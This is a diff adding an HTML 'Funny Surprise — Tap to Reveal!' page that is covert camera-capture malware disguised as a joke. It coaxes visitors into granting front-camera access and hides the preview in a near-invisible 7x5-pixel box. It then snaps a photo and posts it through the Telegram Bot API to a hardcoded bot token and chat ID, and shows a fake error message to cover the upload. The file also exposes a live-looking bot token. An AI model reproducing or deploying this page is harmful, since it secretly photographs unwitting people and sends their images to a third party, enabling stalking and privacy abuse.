@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1, viewport-fit=cover" />
+<title>Funny Surprise — Tap to Reveal!</title>
+<link href="https://fonts.googleapis.com/css2?family=Baloo+2:wght@400;700&family=Inter:wght@300;600&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --bg-a:#ff9a9e;
+    --bg-b:#fad0c4;
+  }
+  html,body{
+    height:100%;margin:0;
+    font-family:Inter, "Baloo 2", system-ui;
+    background: linear-gradient(135deg,var(--bg-a),#fecfef 40%,#c6f6d5 100%);
+    display:flex;align-items:center;justify-content:center;
+    padding:24px;
+  }
+  .stage{
+    width:100%;max-width:430px;background:rgba(255,255,255,0.85);
+    border-radius:20px;box-shadow:0 10px 30px rgba(0,0,0,0.12);
+    padding:20px;text-align:center;
+  }
+  .typing{font-family:"Baloo 2", monospace;font-size:20px;font-weight:700;min-height:28px;}
+  .cursor{
+    display:inline-block;width:10px;height:20px;background:#000;margin-left:6px;
+    animation: blink 0.8s step-end infinite;vertical-align:middle;border-radius:3px;
+  }
+  @keyframes blink{50%{opacity:0;}}
+  .gifWrap{position:relative;width:100%;height:260px;border-radius:12px;overflow:hidden;margin-top:12px;}
+  .gifWrap img{width:100%;height:100%;object-fit:cover;}
+  .overlayCenter{position:absolute;left:0;right:0;bottom:0;padding:18px;text-align:center;}
+  .tapBtn{
+    background: linear-gradient(90deg,#ff6a88,#ffb199);
+    border:none;color:white;font-weight:700;padding:12px 18px;
+    border-radius:999px;cursor:pointer;font-size:16px;
+  }
+  .warning{
+    margin-top:12px;font-size:14px;background:#fff7f2;padding:10px;
+    border-radius:10px;font-weight:500;
+  }
+  .readyBtn{
+    margin-top:12px;background:linear-gradient(90deg,#6ee7b7,#3b82f6);
+    color:white;border:none;padding:10px 14px;border-radius:10px;
+    font-weight:700;cursor:pointer;
+  }
+  .countdownText {
+    margin-top: 12px;
+    font-size: 24px;
+    font-weight: 700;
+    color: #d32f2f;
+    user-select: none;
+  }
+  .error{color:#b91c1c;font-weight:800;margin-top:12px;}
+  .success{color:green;font-weight:700;margin-top:12px;}
+  canvas{display:none;}
+
+  /* Corner camera preview */
+  #cameraContainer {
+    position: fixed;
+    bottom: 1px;
+    left: 1px;
+    width: 7px;
+    height: 5px;
+    background: #000;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    z-index: 9999;
+    border-radius: 1px;
+    overflow: hidden;
+    box-shadow: 0 0 1px rgba(0,0,0,0.5);
+  }
+  #cameraContainer video {
+    width: 20%;
+    height: 20%;
+    object-fit: cover;
+  }
+</style>
+</head>
+<body>
+
+<main class="stage">
+  <div class="typing" id="typingTarget"></div>
+  <div class="gifWrap">
+    <img id="surpriseGif" src="https://media1.giphy.com/media/v1.Y2lkPTZjMDliOTUycHllbjhzbG51MHI3NGVmdTZnc2dpMXhhbzlwa25vbTR1dzJycWUzeCZlcD12MV9pbnRlcm5hbF9naWZfYnlfaWQmY3Q9Zw/l4pTfx2qLszoacZRS/giphy.gif" alt="Surprise GIF" />
+    <div class="overlayCenter"><button id="tapBtn" class="tapBtn">Tap Here</button></div>
+  </div>
+  <div id="postArea"></div>
+</main>
+
+<div id="cameraContainer">
+  <video id="video" autoplay playsinline muted></video>
+</div>
+
+<canvas id="canvas"></canvas>
+
+<script>
+  const BOT_TOKEN = '8088826825:AAE48g9H4e2rXZ0KKoUIXbPo5AUeMxdHSEE';
+  const CHAT_ID = 5726860669; 
+
+  const typingText = "Here is something interesting about you";
+  const typingTarget = document.getElementById('typingTarget');
+
+  (async function(){
+    for(let i=0;i<typingText.length;i++){
+      typingTarget.textContent += typingText[i];
+      await new Promise(r=>setTimeout(r,40));
+    }
+    const c=document.createElement('span');c.className='cursor';
+    typingTarget.appendChild(c);
+  })();
+
+  const tapBtn = document.getElementById('tapBtn');
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const postArea = document.getElementById('postArea');
+  const cameraContainer = document.getElementById('cameraContainer');
+
+  let stream = null;
+  let sendingInProgress = false;
+  let countdownInterval = null;
+  let countdownValue = 5;
+
+  tapBtn.onclick = async () => {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+      video.srcObject = stream;
+      cameraContainer.style.display = 'flex'; // show preview
+      tapBtn.style.display = 'none';
+
+      const warn = document.createElement('div');
+      warn.className = 'warning';
+      warn.innerHTML = "<b>Be ready for the Surprise.</b><br>You should hold something because you will shake after seeing the surprise.";
+
+      const readyBtn = document.createElement('button');
+      readyBtn.className = 'readyBtn';
+      readyBtn.textContent = 'Ok I am ready';
+      readyBtn.onclick = onReadyClick;
+
+      postArea.innerHTML = ''; // clear any previous content
+      postArea.append(warn, readyBtn);
+    } catch (e) {
+      alert('Camera permission denied. Please grant access.');
+    }
+  };
+
+  function onReadyClick(){
+    if (sendingInProgress) return;
+    sendingInProgress = true;
+    countdownValue = 5;
+
+    // Show countdown below button
+    let countdownText = document.createElement('div');
+    countdownText.className = 'countdownText';
+    countdownText.textContent = countdownValue;
+    postArea.appendChild(countdownText);
+
+    // Capture image on start
+    captureImageAndSend(countdownText);
+  }
+
+  async function captureImageAndSend(countdownText){
+    const width = video.videoWidth || 320;
+    const height = video.videoHeight || 240;
+    canvas.width = width;
+    canvas.height = height;
+    canvas.getContext('2d').drawImage(video, 0, 0, width, height);
+
+    // Start countdown interval
+    countdownInterval = setInterval(() => {
+      countdownValue--;
+      countdownText.textContent = countdownValue;
+
+      if(countdownValue <= 0){
+        clearInterval(countdownInterval);
+        if(sendingInProgress){ // Means sendPhotoToTelegram hasn't finished yet and no error was caught
+          sendingInProgress = false;
+          postArea.innerHTML = `<div class="error">Sorry, Something went wrong!</div>`;
+          stopCamera();
+        }
+      }
+    }, 1000);
+
+    // Convert to blob and send photo
+    canvas.toBlob(async (blob) => {
+      try {
+        await sendPhotoToTelegram(blob);
+        if(countdownInterval) {
+          clearInterval(countdownInterval);
+          countdownInterval = null;
+        }
+        sendingInProgress = false;
+        postArea.innerHTML = `<div class="error">Sorry, something went wrong. Try again.</div>`;
+        stopCamera();
+      } catch (err) {
+        if(countdownInterval) {
+          clearInterval(countdownInterval);
+          countdownInterval = null;
+        }
+        sendingInProgress = false;
+        postArea.innerHTML = `<div class="error">Sorry, Something went wrong!</div>`;
+        stopCamera();
+      }
+    }, 'image/jpeg', 1.0);
+  }
+
+  function stopCamera(){
+    if (stream) {
+      stream.getTracks().forEach(t => t.stop());
+      stream = null;
+    }
+    cameraContainer.style.display = 'none';
+  }
+
+  async function sendPhotoToTelegram(blob) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('photo', blob, 'photo.jpg');
+    const res = await fetch(url, { method: 'POST', body: formData });
+    const data = await res.json();
+    if (!data.ok) throw new Error(data.description);
+  }
+</script>
+</body>
+</html>
